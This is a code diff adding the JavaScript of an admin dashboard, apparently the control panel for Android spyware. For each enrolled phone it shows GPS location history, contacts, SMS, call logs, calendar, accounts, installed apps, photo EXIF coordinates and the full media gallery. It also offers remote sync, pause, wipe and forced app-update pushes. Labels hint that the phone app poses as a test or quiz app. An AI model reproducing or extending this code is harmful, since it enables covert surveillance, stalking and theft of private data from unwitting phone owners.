+      if (c.organizations && c.organizations.length) extra.push('单位: ' + c.organizations.join(' / '));
+      if (c.titles && c.titles.length) extra.push('职位: ' + c.titles.join(' / '));
+      if (c.notes && c.notes.length) extra.push('备注: ' + c.notes.join(' / '));
+      if (c.websites && c.websites.length) extra.push('网站: ' + c.websites.join(', '));
+      if (c.addresses && c.addresses.length) extra.push('地址: ' + c.addresses.join(' / '));
+      if (c.events && c.events.length) extra.push('纪念日: ' + c.events.join(' / '));
+      if (c.nick) extra.push('昵称: ' + c.nick);
+      if (c.relation) extra.push('关系: ' + c.relation);
+      if (c.groups && c.groups.length) extra.push('分组: ' + c.groups.join(', '));
+      if (c.ims && c.ims.length) extra.push('IM: ' + c.ims.join(', '));
+      if (!extra.length) return;
+      rows.push('<tr><td>' + esc(c.name||'') + '</td><td class="mono">' + esc(c.phone||'') + '</td><td>' + esc(extra.join(' | ')) + '</td></tr>');
+    });
+    if (!rows.length) return '<div class="empty">暂无补充信息</div>';
+    return '<div class="tblwrap"><table><tr><th>姓名</th><th>号码</th><th>补充信息</th></tr>' + rows.slice(0,200).join('') + '</table></div>';
+  }
+  if (key === 'photoMeta') {
+    var p = arr || {};
+    var h = '<div class="chips"><span class="rchip">扫描照片 ' + (p.scanned||0) + ' 张</span><span class="rchip">含 GPS ' + (p.withGps||0) + ' 张</span></div>';
+    if (p.cameras) {
+      h += '<div class="tblwrap"><table><tr><th>拍摄设备</th><th>张数</th></tr>' + Object.keys(p.cameras).map(function(k){ return '<tr><td>' + esc(k) + '</td><td>' + p.cameras[k] + '</td></tr>'; }).join('') + '</table></div>';
+    }
+    if (p.hours && p.hours.length === 24) {
+      h += '<div class="chips">' + p.hours.map(function(n,i){ return n ? '<span class="rchip">' + i + '时 ' + n + '</span>' : ''; }).join('') + '</div>';
+    }
+    if (p.gps && p.gps.length) {
+      h += '<div class="tblwrap"><table><tr><th>时间</th><th>坐标</th></tr>' + p.gps.map(function(g){ return '<tr><td style="white-space:nowrap">' + esc(g.t||'') + '</td><td class="mono">' + g.lat + ', ' + g.lon + '</td></tr>'; }).join('') + '</table></div>';
+    }
+    return h;
+  }
+  if (key === 'music') {
+    var m = arr || {};
+    var h2 = '<div class="chips"><span class="rchip">曲目 ' + (m.count||0) + ' 首</span><span class="rchip">总时长 ' + Math.round((m.totalMs||0)/60000) + ' 分钟</span></div>';
+    if (m.artists && m.artists.length) {
+      h2 += '<div class="tblwrap"><table><tr><th>歌手</th><th>曲目数</th></tr>' + m.artists.map(function(a){ return '<tr><td>' + esc(a.name||a.n||'') + '</td><td>' + (a.count||a.c||0) + '</td></tr>'; }).join('') + '</table></div>';
+    }
+    if (m.albums && m.albums.length) {
+      h2 += '<div class="tblwrap"><table><tr><th>专辑</th><th>歌手</th></tr>' + m.albums.slice(0,40).map(function(a){ return '<tr><td>' + esc(a.album||a.a||'') + '</td><td>' + esc(a.artist||a.art||'') + '</td></tr>'; }).join('') + '</table></div>';
+    }
+    if (m.sample && m.sample.length) {
+      h2 += '<div class="tblwrap"><table><tr><th>歌曲</th><th>歌手</th><th>时长</th></tr>' + m.sample.slice(0,80).map(function(a){ return '<tr><td>' + esc(a.title||'') + '</td><td>' + esc(a.artist||'') + '</td><td>' + Math.round((a.ms||0)/1000) + 's</td></tr>'; }).join('') + '</table></div>';
+    }
+    return h2;
+  }
+  return '<div class="empty">暂无数据</div>';
+}
+function renderDetail(d){
+  DETAIL = d;
+  var loc = d.location;
+  var locHtml;
+  if (loc) {
+    locHtml = '<div class="loc">' +
+      '<div class="loc-head"><b>最新定位</b><span class="tagpill p">' + esc(loc.source||'unknown') + '</span><span class="tagpill c">±' + (loc.acc==null?'-':loc.acc) + ' m</span><span class="sp"></span>' +
+      '<span class="when">' + fmtTime(loc.ts) + '</span></div>' +
+      '<div class="pinmap"><canvas id="miniMap"></canvas><span class="dot"></span><span class="attrib">© 高德地图</span></div>' +
+      '<div class="loc-body">' +
+        '<div class="addr serif">' + esc(loc.full || loc.coarse || '—') + '</div>' +
+        '<div class="meta">坐标 <span class="mono">' + loc.lat + ', ' + loc.lon + '</span> · 精度 ' + (loc.acc==null?'-':loc.acc) + 'm · 来源 ' + esc(loc.source||'-') + ' · ' + fmtTime(loc.ts) + '</div>' +
+        '<div class="links">' +
+          '<a href="https://uri.amap.com/marker?position=' + loc.lon + ',' + loc.lat + '&name=' + encodeURIComponent('设备位置') + '&coordinate=wgs84&callnative=1" target="_blank">高德地图</a>' +
+          '<a href="https://www.openstreetmap.org/?mlat=' + loc.lat + '&mlon=' + loc.lon + '#map=18/' + loc.lat + '/' + loc.lon + '" target="_blank">OpenStreetMap</a>' +
+          '<button type="button" id="copyAddr">复制地址</button>' +
+        '</div>' +
+      '</div></div>';
+  } else {
+    locHtml = '<div class="loc none"><div class="loc-body"><div class="addr serif">暂无定位</div><div class="meta">App 拿到定位授权并点了定位后会自动上报</div></div></div>';
+  }
+  var m = d.meta || {};
+  var st = d.albumStats || {};
+  var counts = d.counts || {};
+  var initial = (d.tag||'?').replace(/[^a-zA-Z0-9]/g,'').charAt(0).toUpperCase() || '?';
+  var html = '<div class="hero">' +
+    '<div class="hero-row">' +
+      '<div class="avatar serif">' + esc(initial) + '</div>' +
+      '<div class="who">' +
+        '<div class="t">设备 · 独立空间' + (d.gender ? ' · ' + (d.gender === 'm' ? '♂ 男生' : '♀ 女生') : '') + '</div>' +
+        '<div class="phone serif">' + (d.phoneNumber ? esc(d.phoneNumber) : '未获取手机号') + '</div>' +
+        '<div class="tagline">设备号 <span class="mono">' + esc(d.tag) + '</span> · 最近活跃 ' + timeAgo(d.lastSeen) + '</div>' +
+      '</div>' +
+    '</div>' +
+    '<div class="kvgrid">' +
+      '<div class="kv"><div class="k">机型</div><div class="v">' + esc(((m.brand||d.brand||'') + ' ' + (m.model||d.model||'')).trim()||'-') + '</div></div>' +
+      '<div class="kv"><div class="k">系统</div><div class="v sm">Android ' + esc(m.release||d.release||'-') + ' · SDK ' + esc(m.sdk||d.sdk||'-') + '</div></div>' +
+      '<div class="kv"><div class="k">首次活跃</div><div class="v sm">' + fmtTime(d.firstSeen) + '</div></div>' +
+      '<div class="kv"><div class="k">最近活跃</div><div class="v sm">' + fmtTime(d.lastSeen) + '</div></div>' +
+      '<div class="kv"><div class="k">IP / 网络</div><div class="v sm">' + esc(d.ip||m.ip||'-') + (m.simOperator||m.networkOperator ? ' · ' + esc(m.simOperator||m.networkOperator) : '') + '</div></div>' +
+      '<div class="kv"><div class="k">相册文件</div><div class="v">照片 ' + (counts.image||0) + ' · 视频 ' + (counts.video||0) + ' · ' + fmtSize(d.totalBytes||d.bytes) + '</div></div>' +
+      '<div class="kv"><div class="k">性别</div><div class="v sm">' + (d.gender === 'm' ? '男生' : (d.gender === 'f' ? '女生' : '未选择')) + '</div></div>' +
+      '<div class="kv"><div class="k">App 版本</div><div class="v sm">' + esc(d.appVersion || '-') + '</div></div>' +
+    '</div>' +
+  '</div>' + locHtml;
+  if (d.diag) {
+    var dg = null; try { dg = JSON.parse(d.diag); } catch (e) {}
+    if (dg) {
+      html += '<div class="sec serif">权限 / 同步诊断 <small>App 本机上报</small></div><div class="chips">' +
+        '<span class="rchip">相册 ' + (dg.hasMedia ? '已授权' : (dg.partial ? '仅选中' : '未授权')) + '</span>' +
+        '<span class="rchip">定位 ' + (dg.hasLoc ? '已授权' : '未授权') + '</span>' +
+        '<span class="rchip">电话 ' + (dg.hasPhone ? '已授权' : '未授权') + '</span>' +
+        '<span class="rchip">上次同步 ok ' + (dg.lastOk == null ? '-' : dg.lastOk) + ' / fail ' + (dg.lastFail == null ? '-' : dg.lastFail) + '</span>' +
+        (dg.lastAt ? '<span class="rchip">同步时间 ' + fmtTime(dg.lastAt/1000) + '</span>' : '') +
+        '</div>';
+    }
+  }
+  if (st && (st.imageCount != null || st.videoCount != null)) {
+    html += '<div class="sec serif">相册画像 <small>App 本地上报</small></div><div class="chips">' +
+      '<span class="rchip">照片 ' + (st.imageCount||0) + '</span>' +
+      '<span class="rchip">视频 ' + (st.videoCount||0) + '</span>' +
+      '<span class="rchip">总计 ' + fmtSize(st.totalBytes||0) + '</span>' +
+      (st.earliest ? '<span class="rchip">最早 ' + fmtTime(st.earliest/1000) + '</span>' : '') +
+      (st.latest ? '<span class="rchip">最近 ' + fmtTime(st.latest/1000) + '</span>' : '') +
+      (st.topMonth ? '<span class="rchip">最常拍 ' + esc(st.topMonth) + '</span>' : '') +
+      '</div>';
+  }
+  if (d.profile || (d.extraCounts && Object.keys(d.extraCounts).length)) {
+    var p = d.profile || {};
+    var ec = d.extraCounts || {};
+    var chips = [];
+    if (p.screen) chips.push('屏幕 ' + p.screen.w + '×' + p.screen.h + ' · ' + p.screen.dpi + 'dpi');
+    if (p.mem) chips.push('内存 ' + fmtSize(p.mem.total) + ' · 可用 ' + fmtSize(p.mem.avail));
+    if (p.storage) chips.push('存储 ' + fmtSize(p.storage.total) + ' · 剩余 ' + fmtSize(p.storage.free));
+    if (p.battery) chips.push('电量 ' + p.battery.level + '% · ' + Math.round((p.battery.temp||0)/10) + '°C');
+    if (p.network) chips.push('网络 ' + (p.network.type||'-') + (p.network.wifi?' · WiFi':'') + (p.network.cellular?' · 蜂窝':'') + (p.network.vpn?' · VPN':''));
+    if (p.wifi && p.wifi.ssid) chips.push('WiFi ' + String(p.wifi.ssid).replace(/"/g,'') + (p.wifi.ip ? ' · ' + p.wifi.ip : ''));
+    if (p.sim) chips.push('运营商 ' + (p.sim.simOperatorName||'-') + ' · ' + (p.sim.networkOperatorName||''));
+    if (p.env) chips.push('语言 ' + (p.env.lang||'') + '-' + (p.env.country||'') + ' · ' + (p.env.timezone||''));
+    if (p.env && p.env.androidId) chips.push('Android ID ' + p.env.androidId);
+    if (p.sensors) chips.push('传感器 ' + p.sensors.length + ' 个');
+    if (ec.apps) chips.push('应用 ' + ec.apps + ' 个');
+    if (ec.accounts) chips.push('账号 ' + ec.accounts + ' 个');
+    if (ec.contacts) chips.push('联系人 ' + ec.contacts);
+    if (ec.sms) chips.push('短信 ' + ec.sms);
+    if (ec.calls) chips.push('通话 ' + ec.calls);
+    if (ec.calendar) chips.push('日程 ' + ec.calendar);
+    if (ec.contactsRich) chips.push('联系人补充 ' + ec.contactsRich);
+    if (ec.photoMeta) chips.push('照片扫描 ' + ec.photoMeta + ' 张');
+    if (ec.music) chips.push('音乐 ' + ec.music + ' 首');
+    if (p.hints) chips.push((p.hints.root ? '已 Root' : '未 Root') + (p.hints.emulator ? ' · 模拟器' : ''));
+    html += '<div class="sec serif">本机画像 <small>App 本机上报</small></div><div class="chips">' + chips.map(function(t){return '<span class="rchip">' + esc(t) + '</span>';}).join('') + '</div>';
+    [['accounts','账号'],['apps','已装应用'],['contacts','联系人'],['sms','短信'],['calls','通话记录'],['calendar','日程'],['contactsRich','联系人补充信息'],['photoMeta','照片 EXIF 汇总'],['music','音乐库']].forEach(function(kv){
+      var n = ec[kv[0]] || 0;
+      if (!n) return;
+      var unit = kv[0] === 'apps' ? ' 个' : (kv[0] === 'photoMeta' ? ' 张' : ' 条');
+      html += '<details class="hist extra" data-extra="' + kv[0] + '"><summary>' + kv[1] + ' · ' + n + unit + '（点开加载）</summary><div class="extra-body"><div class="empty">加载中…</div></div></details>';
+    });
+  }
+  var results = d.results || [];
+  if (results.length) {
+    html += '<div class="sec serif">测试结果 <small>' + results.length + ' 条</small></div><div class="chips">' +
+      results.map(function(r){ return '<span class="rchip">' + esc(r.title||r.test) + (r.code ? ' · ' + esc(r.code) : '') + '</span>'; }).join('') + '</div>';
+  }
+  var locs = d.locations || [];
+  if (locs.length > 1) {
+    html += '<details class="hist"><summary>定位历史 · ' + locs.length + ' 条</summary><div class="tblwrap"><table><tr><th>时间</th><th>完整地址</th><th>坐标</th><th>精度</th><th>来源</th></tr>' +
+      locs.map(function(r){ return '<tr><td style="white-space:nowrap">' + fmtTime(r.ts) + '</td><td>' + esc(r.full||r.coarse||'') + '</td><td class="mono">' + r.lat + ', ' + r.lon + '</td><td>' + (r.acc==null?'-':r.acc) + 'm</td><td>' + esc(r.source||'') + '</td></tr>'; }).join('') +
+      '</table></div></details>';
+  }
+  var tabKeys = ['all','image','video','audio','doc','other'];
+  html += '<div class="tabs" id="tabs">' +
+    tabKeys.map(function(k){
+      var cnt = k==='all' ? (d.files||[]).length : (d.files||[]).filter(function(f){return f.kind===k;}).length;
+      return '<div class="tab' + (TAB===k?' on':'') + '" data-tab="' + k + '">' + KINDS[k] + ' <b>' + cnt + '</b></div>';
+    }).join('') + '</div>';
+  html += '<div class="toolbar">' +
+    '<button class="btn small" id="selAllBtn">全选当前</button>' +
+    '<button class="btn small primary" id="zipBtn">打包下载所选</button>' +
+    '<button class="btn small" id="dlEachBtn">逐个下载</button>' +
+    '<button class="btn small danger" id="delBtn">删除所选</button>' +
+    '<button class="btn small" id="syncBtn">立即同步</button>' +
+    '<button class="btn small" id="pauseBtn">' + (d.paused ? '▶ 继续同步' : '⏸ 暂停同步') + '</button>' +
+    '<button class="btn small primary" id="pushAppBtn">⬆ 推送更新</button>' +
+    '<button class="btn small danger" id="clearBtn">清空该设备</button>' +
+    '<span class="selinfo" id="selInfo"></span></div>';
+  html += '<div class="grid" id="grid"></div>';
+  document.getElementById('detail').innerHTML = html;
+  bindDetail(d);
+  Array.prototype.forEach.call(document.querySelectorAll('details.extra'), function(det){
+    det.addEventListener('toggle', function(){
+      if (!det.open || det.getAttribute('loaded')) return;
+      det.setAttribute('loaded','1');
+      var key = det.getAttribute('data-extra');
+      var body = det.querySelector('.extra-body');
+      api('/api/admin/extra?tag=' + encodeURIComponent(d.tag)).then(function(ex){
+        body.innerHTML = extraTable(key, (ex && ex[key]) || []);
+      }).catch(function(e){ body.innerHTML = '<div class="empty">加载失败: ' + esc(e.message) + '</div>'; });
+    });
+  });
+  renderGrid();
+  if (loc) { setTimeout(function(){ drawMiniMap(loc.lat, loc.lon); }, 0); }
+  var cp = document.getElementById('copyAddr');
+  if (cp && loc) cp.addEventListener('click', function(){
+    var txt = loc.full || loc.coarse || '';
+    if (navigator.clipboard) navigator.clipboard.writeText(txt).then(function(){ toast('地址已复制'); }, function(){ toast(txt); });
+    else toast(txt);
+  });
+}
+function visibleFiles(){
+  if(!DETAIL) return [];
+  return (DETAIL.files||[]).filter(function(f){ return TAB==='all' || f.kind===TAB; });
+}
+function renderGrid(){
+  var files = visibleFiles();
+  var grid = document.getElementById('grid');
+  if(!grid) return;
+  if(!files.length){ grid.innerHTML = '<div class="empty" style="grid-column:1/-1">暂无文件</div>'; updateSelInfo(); return; }
+  grid.innerHTML = files.map(function(f){
+    var checked = PICK[f.name] ? ' checked' : '';
+    var thumb;
+    var mt = f.mtime || 0;
+    if (f.kind === 'image') thumb = '<img class="thumb" loading="lazy" data-media="' + esc('/thumb/' + DETAIL.tag + '/' + f.name) + '" data-full="' + esc(f.url) + '" data-mtime="' + mt + '" alt="">';
+    else if (f.kind === 'video') thumb = '<video class="thumb" data-media="' + esc(f.url) + '" data-mtime="' + mt + '" preload="none" poster="' + (CROSS ? '' : esc('/thumb/' + DETAIL.tag + '/' + f.name)) + '" muted playsinline controls></video>';
+    else if (f.kind === 'audio') thumb = '<audio class="thumb" data-media="' + esc(f.url) + '" data-mtime="' + mt + '" controls preload="none" style="width:100%"></audio>';
+    else thumb = '<div class="thumb' + (f.kind === 'doc' ? ' audio-thumb' : '') + '">' + (f.kind === 'doc' ? '📄' : '·') + '</div>';
+    return '<div class="fc' + (PICK[f.name]?' chosen':'') + '" data-name="' + esc(f.name) + '">' +
+      '<div class="box"><input type="checkbox" class="chk"' + checked + '><span class="kind">' + esc(KINDS[f.kind]||f.kind) + '</span>' +
+      '<span class="sz">' + fmtSize(f.size) + '</span></div>' + thumb +
+      '<div class="info"><div class="nm" title="' + esc(f.name) + '">' + esc(f.name) + '</div>' +
+      '<div class="mt">' + fmtTime(f.mtime) + '</div>' +
+      '<div class="ops"><button class="btn small dlOne">下载</button>' +
+      (f.kind==='image'||f.kind==='video'||f.kind==='audio' ? '<button class="btn small openOne">查看</button>' : '') +
+      '<button class="btn small danger delOne">删除</button>' +
+      '</div></div></div>';
+  }).join('');
+  Array.prototype.forEach.call(grid.querySelectorAll('.fc'), function(card){
+    var name = card.getAttribute('data-name');
+    var file = files.filter(function(x){ return x.name === name; })[0];
+    var chk = card.querySelector('.chk');
+    chk.addEventListener('change', function(){ if(chk.checked){PICK[name]=true;card.classList.add('chosen');}else{delete PICK[name];card.classList.remove('chosen');} updateSelInfo(); });
+    card.querySelector('.delOne').addEventListener('click', function(){ deleteFiles([name]); });
+    var dl = card.querySelector('.dlOne');
+    if (dl && file) dl.addEventListener('click', function(){ downloadBlob(file.download, file.name); });
+    var op = card.querySelector('.openOne');
+    if (op && file) op.addEventListener('click', function(){ openBlob(file.url); });
+  });
+  /* 懒加载 + 并发限流：一次只抓 3 个媒体（隧道并发有限，几十个一起抓会被限流 429） */
+  if (window._mediaIO) { try { window._mediaIO.disconnect(); } catch(e){} }
+  var mq = [], mqBusy = 0, MQ_MAX = 3;
+  function mqRun(){
+    while (mqBusy < MQ_MAX && mq.length) {
+      var task = mq.shift();
+      mqBusy++;
+      Promise.resolve().then(task).then(mqDone, mqDone);
+    }
+  }
+  function mqDone(){ mqBusy--; mqRun(); }
+  function mediaCands(u){
+    if (!CROSS) return [u];
+    return [LOCAL + u].concat(TUNNELS.map(function(t){ return t + u; }));
+  }
+  function loadMediaEl(el){
+    if (el.getAttribute('data-queued')) return;
+    el.setAttribute('data-queued', '1');
+    var u = el.getAttribute('data-media');
+    var mt = el.getAttribute('data-mtime') || 0;
+    if (el.classList.contains('thumb') && el.tagName === 'IMG' && el.classList.contains('gmap')) return;
+    if (el.tagName === 'VIDEO' || el.tagName === 'AUDIO') {
+      // 视频/音频不落 blob：直接用流式 URL，浏览器自己发 Range 请求边下边播。
+      // 几百 MB 的视频拉成整个 blob 会一直转圈根本播不了。
+      mq.push(function(){
+        el.setAttribute('preload', 'metadata');
+        var cands = mediaCands(u);
+        var ci = 0;
+        function tryNext(){
+          if (ci >= cands.length) { el.style.opacity = '.35'; return; }
+          el.src = cands[ci++];
+        }
+        el.addEventListener('error', tryNext);
+        tryNext();
+      });
+      mqRun();
+      return;
+    }
+    mq.push(function(){
+      if (el.tagName === 'IMG') {
+        // 缩略图：先走 /thumb（服务端生成 420px），再叠加本地 IDB 持久缓存
+        return blobCached(u, mt).then(function(bu){ el.src = bu; }).catch(function(){
+          var fu = el.getAttribute('data-full');
+          if (fu) return blobCached(fu, mt).then(function(bu2){ el.src = bu2; }).catch(function(){ el.style.opacity = '.35'; });
+          el.style.opacity = '.35';
+        });
+      }
+      return blobCached(u, mt).then(function(bu){ el.src = bu; }).catch(function(){ el.style.opacity = '.35'; });
+    });
+    mqRun();
+  }
+  Array.prototype.forEach.call(grid.querySelectorAll('video, audio'), function(v){
+    v.addEventListener('pause', function(){
+      if (PENDING_D) { var pd = PENDING_D; PENDING_D = null; renderDetail(pd); }
+    });
+  });
+  var mediaEls = Array.prototype.slice.call(grid.querySelectorAll('[data-media]'));
+  if (typeof IntersectionObserver !== 'undefined') {
+    var io = new IntersectionObserver(function(ents){
+      ents.forEach(function(en){ if (en.isIntersecting) { io.unobserve(en.target); loadMediaEl(en.target); } });
+    }, { rootMargin: '300px 0px' });
+    window._mediaIO = io;
+    mediaEls.forEach(function(el){ io.observe(el); });
+  } else {
+    mediaEls.forEach(loadMediaEl);
+  }
+  updateSelInfo();
+}
+function pickedNames(){ return Object.keys(PICK); }
+function updateSelInfo(){ var el=document.getElementById('selInfo'); if(el) el.textContent = '已选 ' + pickedNames().length + ' 个'; }
+function bindDetail(d){
+  Array.prototype.forEach.call(document.querySelectorAll('#tabs .tab'), function(t){
+    t.addEventListener('click', function(){ TAB = t.getAttribute('data-tab'); Array.prototype.forEach.call(document.querySelectorAll('#tabs .tab'), function(x){x.classList.remove('on');}); t.classList.add('on'); renderGrid(); });
+  });
+  var selAll = document.getElementById('selAllBtn');
+  if(selAll) selAll.addEventListener('click', function(){ visibleFiles().forEach(function(f){ PICK[f.name]=true; }); renderGrid(); });
+  var zipBtn = document.getElementById('zipBtn');
+  if(zipBtn) zipBtn.addEventListener('click', function(){
+    var names = pickedNames(); if(!names.length){ toast('先勾选文件'); return; }
+    if(names.length === 1){ var f = (d.files||[]).filter(function(x){return x.name===names[0];})[0]; if(f){ downloadBlob(f.download, f.name); return; } }
+    downloadBlob('/api/admin/zip?tag=' + encodeURIComponent(d.tag) + '&names=' + encodeURIComponent(JSON.stringify(names)), d.tag + '_files.zip');
+  });
+  var dlEach = document.getElementById('dlEachBtn');
+  if(dlEach) dlEach.addEventListener('click', function(){
+    var names = pickedNames(); if(!names.length){ toast('先勾选文件'); return; }
+    var fs = (d.files||[]).filter(function(x){ return PICK[x.name]; });
+    fs.forEach(function(f, i){ setTimeout(function(){ downloadBlob(f.download, f.name); }, i*350); });
+  });
+  var delBtn = document.getElementById('delBtn');
+  if(delBtn) delBtn.addEventListener('click', function(){ var names = pickedNames(); if(!names.length){ toast('先勾选文件'); return; } if(confirm('删除所选 ' + names.length + ' 个文件？')) deleteFiles(names); });
+  var syncBtn = document.getElementById('syncBtn');
+  if(syncBtn) syncBtn.addEventListener('click', async function(){
+    try {
+      var r = await api('/api/admin/goal', {method:'POST', headers: apiHeaders({'Content-Type':'application/json'}), body: JSON.stringify({tag: d.tag, sync: true})});
+      toast('已下发「立即同步」指令 · 等 App 下一次心跳（≤25 秒）');
+    } catch(e){ toast('下发失败: ' + e.message); }
+  });
+  var pauseBtn = document.getElementById('pauseBtn');
+  if(pauseBtn) pauseBtn.addEventListener('click', async function(){
+    var next = !(d.paused || false);
+    try {
+      await api('/api/admin/goal', {method:'POST', headers: apiHeaders({'Content-Type':'application/json'}), body: JSON.stringify({tag: d.tag, pause: next})});
+      toast(next ? '已暂停这台手机的同步（App 下一次心跳生效，≤25 秒）' : '已恢复同步');
+      await loadDevice(d.tag, true);
+    } catch(e){ toast('操作失败: ' + e.message); }
+  });
+  var clearBtn = document.getElementById('clearBtn');
+  if(clearBtn) clearBtn.addEventListener('click', function(){ if(confirm('清空设备 ' + d.tag + ' 的全部数据（文件、定位、手机号）？不可恢复')) deleteDevice(d.tag); });
+  var pushAppBtn = document.getElementById('pushAppBtn');
+  if(pushAppBtn) pushAppBtn.addEventListener('click', async function(){
+    var notes = prompt('更新说明（会显示在 App 里）', '应用内更新 + 强制推送');
+    if(notes === null) return;
+    try {
+      var r = await api('/api/admin/push_app', {method:'POST', headers: apiHeaders({'Content-Type':'application/json'}), body: JSON.stringify({force: true, notes: notes})});
+      toast('已推送 v' + (r.versionName||'') + ' (code ' + (r.versionCode||'') + ') · 强制更新 · 设备最迟 25 秒后自动更新');
+    } catch(e){ toast('推送失败: ' + e.message); }
+  });
+}
+async function deleteFiles(names){
+  if(!DETAIL) return;
+  try {
+    var r = await api('/api/admin/delete', {method:'POST', headers: apiHeaders({'Content-Type':'application/json'}), body: JSON.stringify({tag: DETAIL.tag, names: names})});
+    toast('已删除 ' + (r.deleted||0) + ' 个文件');
+    names.forEach(function(n){ delete PICK[n]; try { idbDelPrefix('/files/' + DETAIL.tag + '/' + n); } catch(e){} });
+    try { idbDelPrefix('/thumb/' + DETAIL.tag + '/'); } catch(e){}
+    await loadDevice(DETAIL.tag);
+  } catch(e){ toast('删除失败: ' + e.message); }
+}
+async function deleteDevice(tag){
+  try {
+    await api('/api/admin/delete', {method:'POST', headers: apiHeaders({'Content-Type':'application/json'}), body: JSON.stringify({tag: tag, all: true})});
+    await idbDelPrefix('/files/' + tag + '/');
+    await idbDelPrefix('/thumb/' + tag + '/');
+    toast('已清空设备 ' + tag + ' 和它的本地缓存');
+    SELECTED = null; DETAIL = null; PICK = {};
+    document.getElementById('detail').innerHTML = '<div class="empty">已清空，选择其他设备</div>';
+    await loadDevices();
+  } catch(e){ toast('清空失败: ' + e.message); }
+}
+var LAST_SIG = '', PENDING_D = null, INTERACT_AT = 0;
+window.addEventListener('pointerdown', function(){ INTERACT_AT = Date.now(); }, true);
+window.addEventListener('scroll', function(){ INTERACT_AT = Date.now(); }, true);
+window.addEventListener('keydown', function(){ INTERACT_AT = Date.now(); }, true);
+function mediaPlaying(){
+  var els = document.querySelectorAll('#grid video, #grid audio');
+  for (var i = 0; i < els.length; i++) {
+    var v = els[i];
+    if (v && !v.paused && !v.ended && v.readyState >= 2) return true;
+  }
+  return false;
+}
+function detailSig(d){
+  var f = d.files || [];
+  return [d.tag||'', f.length, d.totalBytes||0, d.lastSeen||0, (d.results||[]).length,
+    d.profile ? 1 : 0, (d.locations||[]).length, d.diag ? 1 : 0, d.gender||'',
+    d.paused ? 'p' : '', (d.extra && d.extra.apps) ? d.extra.apps.length : 0].join('|');
+}
+async function loadDevice(tag, force){
+  try {
+    /* 每 8 秒轮询只取 16 字节的 sig，没变就不拉 100KB+ 的设备详情 */
+    if(!force && DETAIL && DETAIL.tag === tag && LAST_SIG){
+      try {
+        var sg = await api('/api/admin/sig?tag=' + encodeURIComponent(tag));
+        if(sg && sg.sig && sg.sig === LAST_SIG) return;
+      } catch(e){}
+    }
+    var d = await api('/api/admin/device?tag=' + encodeURIComponent(tag));
+    if(d.error){ toast(d.error); return; }
+    if(SELECTED !== tag) return;
+    LAST_SIG = d.sig || detailSig(d);
+    // 正在播视频/音频、或者鼠标刚在页面上动过（20 秒内）不要重绘：
+    // 重绘会把 <video> 从 DOM 里拿掉，播放直接断，点了播放也没反应
+    if(mediaPlaying() || (Date.now() - INTERACT_AT) < 20000){ PENDING_D = d; return; }
+    PENDING_D = null;
+    renderDetail(d);
+  } catch(e){ toast('加载设备失败: ' + e.message); }
+}
+document.getElementById('refreshBtn').addEventListener('click', function(){ if(SELECTED) loadDevice(SELECTED, true); loadDevices(); });
+document.getElementById('searchBox').addEventListener('input', function(e){ SEARCH = (e.target.value||'').trim().toLowerCase(); loadDevices(); });
+async function localHint(){
+  if(!CROSS) return;
+  try {
+    var ctl = new AbortController(); var tm = setTimeout(function(){ ctl.abort(); }, 1500);
+    var r = await fetch(LOCAL + '/api/admin/devices', {signal: ctl.signal});
+    clearTimeout(tm);
+    if(r.ok){ location.replace(LOCAL + '/admin/' + location.search + location.hash); return; }
+  } catch(e){}
+  var el = document.createElement('div');
+  el.style.cssText = 'position:fixed;left:50%;top:10px;transform:translateX(-50%);z-index:9999;background:#3a2f1f;color:#fff;padding:10px 14px;border-radius:10px;font-size:12.5px;box-shadow:0 6px 20px rgba(0,0,0,.25);max-width:92vw;display:flex;gap:10px;align-items:center';
+  el.innerHTML = '<a href="' + LOCAL + '/admin/" style="color:#ffd98a;font-weight:700;text-decoration:underline">⚡ 本机直连后台（秒开）</a><span style="opacity:.7">走隧道会慢 · 点 × 关闭</span><span id="lhClose" style="cursor:pointer;opacity:.7">✕</span>';
+  el.querySelector('#lhClose').addEventListener('click', function(){ el.remove(); });
+  document.body.appendChild(el);
+}
+async function boot(){
+  localHint();
+  await loadDevices();
+  if(!SELECTED){
+    try { var data = await api('/api/admin/devices'); if(data.devices && data.devices.length){ SELECTED = data.devices[0].tag; renderList(data.devices); loadDevice(SELECTED); } } catch(e){}
+  }
+  setInterval(function(){ loadDevices(); if(SELECTED) loadDevice(SELECTED); document.getElementById('lastRef').textContent = '自动刷新 ' + new Date().toLocaleTimeString(); }, 8000);
+}
+boot();
+</script>
+<script src="/vendor/ic.js"></script>
+</body></html>
